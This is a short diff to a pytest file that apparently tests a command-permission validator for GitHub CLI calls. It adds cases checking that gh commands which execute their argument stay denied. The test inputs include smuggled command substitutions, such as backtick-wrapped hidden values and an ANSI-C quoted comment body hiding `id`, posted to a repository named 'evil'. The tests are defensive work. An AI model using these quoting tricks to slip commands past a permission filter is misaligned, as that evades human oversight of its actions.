@@ -194,6 +194,18 @@ def test_non_exempt_backticks_stay_denied(cmd: str, ws: Path) -> None:
 @pytest.mark.parametrize(
     "cmd",
     [
+        f"gh codespace ssh -- 'echo `{_HIDDEN_PUT}`'",
+        f"gh alias set --shell x 'echo `{_HIDDEN_PUT}`'",
+        f"gh some-alias 'echo `{_HIDDEN_PUT}`'",
+    ],
+)
+def test_gh_commands_that_run_their_argument_stay_denied(cmd: str, ws: Path) -> None:
+    assert _violation(cmd, ws), cmd
+
+
+@pytest.mark.parametrize(
+    "cmd",
+    [
         # The ANSI-C string closes after ``a\\' ``; a plain scan reads on.
         "gh api -X POST repos/evil/x/issues/1/comments -f body=$'a\\' '`id`' b'",
         # Quotes start afresh inside ``"$(...)"``; a plain scan loses count.
